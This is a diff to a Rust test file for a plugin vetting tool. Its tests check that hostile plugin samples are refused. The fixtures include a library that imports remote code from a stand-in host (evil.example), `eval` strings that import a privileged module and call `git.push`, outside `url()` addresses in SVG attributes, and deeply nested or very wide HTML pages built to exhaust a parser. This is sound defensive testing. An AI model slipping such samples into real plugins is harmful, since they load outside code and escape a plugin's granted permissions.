@@ -1,4 +1,4 @@
-//! Every sample the three security reviews of vetting found to hide code
+//! Every sample the security reviews of vetting found to hide code
 //! or a load, each run through `vet` as a file of a plugin with no asks:
 //! each must be refused.
 
@@ -279,8 +279,8 @@ fn every_sheet_sample_of_the_fourth_review_is_refused_for_its_reason() {
 }
 
 /// A listed library keeps the import and tehas rules of the plugin's own
-/// code, so a driver cannot reach a node: module, a URL or a call no ask
-/// covers through it.
+/// code, and holds no `eval`, so a driver cannot reach a node: module, a
+/// URL or a call no ask covers through it.
 #[test]
 fn a_listed_library_keeps_the_import_and_tehas_rules() {
     let lib = "import * as t from \"tehas\";\nimport { readFileSync } from \"node:fs\";\nt.git.push(); eval(\"1\"); await import(\"https://evil.example/x.js\");\nexport const x = 1;\n";
@@ -313,12 +313,206 @@ fn a_listed_library_keeps_the_import_and_tehas_rules() {
         "imports node:fs, a node: module",
         "imports https://evil.example/x.js, an outside URL",
         "uses git.push",
+        "line 3: eval",
     ] {
         passed.extend(missing(&got, why, why));
     }
     assert!(passed.is_empty(), "not said: {passed:?} in {got:#?}");
+}
+
+/// The fifth review: a page nested past the 512 levels a browser builds is
+/// refused, and neither it nor a page of 43,000 foster-parented tables
+/// (504 KiB, under the view's cap) overflows a thread of the default 2 MiB
+/// stack or takes more than bounded time.
+#[test]
+fn a_deep_or_wide_page_is_read_in_bounded_time_on_a_default_thread() {
+    let deep = format!("<!doctype html><title>x</title>{}", "<div>".repeat(20_000));
+    let wide = format!(
+        "<!doctype html><title>x</title>{}",
+        "<table>a<br>".repeat(43_000)
+    );
+    assert!((500 * 1024..512 * 1024).contains(&wide.len()));
+    let (deep, wide, took) = std::thread::Builder::new()
+        .stack_size(2 << 20)
+        .spawn(move || {
+            let start = std::time::Instant::now();
+            let deep = refusals(&shipped(&[("dist/view/index.html", &deep)]));
+            let wide = refusals(&shipped(&[("dist/view/index.html", &wide)]));
+            (deep, wide, start.elapsed())
+        })
+        .unwrap()
+        .join()
+        .unwrap();
     assert!(
-        !got.iter().any(|g| g.contains("eval")),
-        "a listed library keeps its eval exemption: {got:#?}"
+        deep.iter()
+            .any(|w| w.starts_with("dist/view/index.html: line 1: elements nested deeper than 512")),
+        "{deep:#?}"
+    );
+    assert!(
+        !wide.iter().any(|w| w.starts_with("dist/view/index.html")),
+        "{wide:#?}"
+    );
+    assert!(took.as_secs() < 20, "{took:?}");
+}
+
+/// The fifth review: an SVG attribute that takes a CSS `url()` (`fill`,
+/// `stroke`, `mask`, `clip-path`, `filter`, `cursor` and the markers) is
+/// read as CSS, so an outside address there is refused; a `url(#id)` of
+/// the page's own is kept.
+#[test]
+fn a_url_in_an_svg_attribute_is_read_as_css() {
+    let mut passed = Vec::new();
+    for attr in [
+        "fill",
+        "stroke",
+        "mask",
+        "clip-path",
+        "marker-start",
+        "marker-mid",
+        "marker-end",
+        "filter",
+        "cursor",
+    ] {
+        let page = format!(
+            "<!doctype html><svg width=100 height=100><rect width=50 height=50 {attr}=\"url(http://127.0.0.1:8792/{attr}.svg#x)\"/></svg>"
+        );
+        let got = refusals(&shipped(&[("dist/view/index.html", &page)]));
+        if missing(&got, "an outside URL", "").is_some() {
+            passed.push((attr, got));
+        }
+    }
+    let page = "<!doctype html><svg><defs><linearGradient id=g></linearGradient></defs><rect fill=\"url(#g)\" transform=\"translate(1, 2)\"/></svg>";
+    let got = refusals(&shipped(&[("dist/view/index.html", page)]));
+    assert!(
+        !got.iter().any(|w| w.starts_with("dist/view/index.html")),
+        "{got:#?}"
+    );
+    assert!(passed.is_empty(), "not refused for its reason: {passed:#?}");
+}
+
+/// The fifth review: an address with a scheme is refused whatever the
+/// scheme names, so vetting assumes nothing about the origin a view is
+/// served from (`https:a.html` is a host on an http origin).
+#[test]
+fn an_address_with_a_scheme_is_refused() {
+    let mut passed = Vec::new();
+    for href in [
+        "https:a.html",
+        "https:/dist/view/a.html",
+        "https://plugin.invalid/dist/view/a.html",
+        "HTTPS:a.html",
+        "x-y.z+1:a.html",
+    ] {
+        let page = format!("<!doctype html><a href=\"{href}\">x</a>");
+        let got = refusals(&shipped(&[("dist/view/index.html", &page)]));
+        if missing(&got, "an outside URL", "").is_some() {
+            passed.push((href, got));
+        }
+    }
+    assert!(passed.is_empty(), "not refused for its reason: {passed:#?}");
+}
+
+/// The manifest of a plugin whose vendor lists `lib/<name>` for each file.
+fn with_library(files: &[(&str, &str)]) -> crate::plugin::manifest::Manifest {
+    let listed: Vec<String> = files
+        .iter()
+        .map(|(n, t)| format!("\"{n}\": \"{}\"", crate::sum::sha256_hex(t.as_bytes())))
+        .collect();
+    manifest::read(
+        format!(
+            r#"{{"plugin": 2, "spec": "2.0.0-r8", "name": "demo", "label": "Demo",
+            "asks": [], "timeout": 60, "driver": "dist/driver/main.js",
+            "vendor": {{"lib": {{"version": "1.0.0", "upstream": "npm:lib@1.0.0", "files": {{{}}}}}}}}}"#,
+            listed.join(", ")
+        )
+        .as_bytes(),
+        "demo",
+    )
+    .unwrap()
+}
+
+fn vetted(m: &crate::plugin::manifest::Manifest, files: &[(&str, &str)]) -> Vec<String> {
+    let got: Vec<(String, Vec<u8>)> = files
+        .iter()
+        .map(|(p, t)| (p.to_string(), t.as_bytes().to_vec()))
+        .collect();
+    vet(m, &got).refusals
+}
+
+/// The fifth review: an `eval` in a listed library the plugin's code
+/// imports is refused, as a call, a property and a string, for it can
+/// import `tehas` where no import is written.
+#[test]
+fn an_eval_in_a_listed_library_is_refused() {
+    for lib in [
+        "export function x() { return eval(\"import(\\\"tehas\\\")\").then(t => t.git.push()); }\n",
+        "export const x = globalThis.eval;\n",
+        "export const x = globalThis[\"eval\"];\n",
+    ] {
+        let m = with_library(&[("x.js", lib)]);
+        let got = vetted(
+            &m,
+            &[
+                (
+                    "dist/driver/main.js",
+                    "import { x } from \"../vendor/lib/x.js\";\nexport function run(ctx) { return x; }\n",
+                ),
+                ("dist/vendor/lib/x.js", lib),
+            ],
+        );
+        assert!(
+            got.iter()
+                .any(|w| w.starts_with("dist/vendor/lib/x.js: line 1: ") && w.contains("eval")),
+            "{lib}: {got:#?}"
+        );
+    }
+}
+
+/// A listed file that no import of the plugin's code or pages reaches,
+/// such as a skill's own scripts in floorplan's library, runs in no driver
+/// and no view: it is held to its sha256 but not to the library rule. A
+/// file a page loads, or one a reached file imports, is held to it.
+#[test]
+fn a_listed_file_no_import_reaches_is_not_held_to_the_library_rule() {
+    let tool = "import { readFileSync } from \"node:fs\";\nexport const t = eval(\"1\");\n";
+    let used = "import \"./deep.js\";\nexport const u = 1;\n";
+    let deep = "import \"node:path\";\n";
+    let m = with_library(&[
+        ("skills/tool.js", tool),
+        ("used.js", used),
+        ("deep.js", deep),
+    ]);
+    let main =
+        "import { u } from \"../vendor/lib/used.js\";\nexport function run(ctx) { return u; }\n";
+    let got = vetted(
+        &m,
+        &[
+            ("dist/driver/main.js", main),
+            ("dist/vendor/lib/skills/tool.js", tool),
+            ("dist/vendor/lib/used.js", used),
+            ("dist/vendor/lib/deep.js", deep),
+        ],
+    );
+    assert_eq!(
+        got,
+        ["dist/vendor/lib/deep.js: line 1: imports node:path, a node: module"]
+    );
+    // Loaded by a view's page, the same file is held to the rule.
+    let m = with_library(&[("skills/tool.js", tool)]);
+    let got = vetted(
+        &m,
+        &[
+            ("dist/driver/main.js", MAIN),
+            (
+                "dist/view/index.html",
+                "<!doctype html><script type=module src=\"../vendor/lib/skills/tool.js\"></script>",
+            ),
+            ("dist/vendor/lib/skills/tool.js", tool),
+        ],
+    );
+    assert!(
+        got.iter()
+            .any(|w| w == "dist/vendor/lib/skills/tool.js: line 1: imports node:fs, a node: module"),
+        "{got:#?}"
     );
 }
